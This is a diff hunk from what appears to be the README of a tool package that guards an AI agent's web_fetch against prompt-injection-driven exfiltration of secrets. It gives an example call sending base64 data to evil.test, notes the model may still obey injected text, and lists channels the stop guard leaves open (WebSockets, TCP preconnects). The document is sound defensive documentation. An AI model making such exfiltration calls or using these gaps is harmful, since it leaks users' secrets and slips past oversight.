@@ -669,7 +669,7 @@ Escape hatches are environment variables (`E2E_PROOF_MCP_FETCH_LIMIT`, `E2E_PROO
 
 None of this is a solution. A single `web_fetch("https://evil.test/?d=<base64>")` defeats every layer here except `scanForSecrets`, and `scanForSecrets` only knows values this package can enumerate. Nothing here changes whether the model chooses to comply with injected text. These guards raise the cost of the naive drip-exfil variant. That's what they do.
 
-**Accepted gaps in the stop guard.** The following channels are not covered by the per-request stop guard on `web_fetch` renders, each for a measured reason (documented in `src/stop-guard.ts`). Engineering-security is reviewing them.
+**Accepted gaps in the stop guard.** The following channels are not covered by the per-request stop guard on `web_fetch` renders. Each is a measured, accepted gap (documented in `src/stop-guard.ts`).
 
 - A page's WebSocket connection to a stopped key is not blocked. CDP Fetch does not pause the WebSocket handshake; Playwright's `routeWebSocket` would put a page-visible mock of the `WebSocket` constructor in the page, which is a stealth cost.
 - Chrome's bare TCP preconnects to an origin are not blocked: they carry no path and send no request bytes, so no store key can be matched to them.
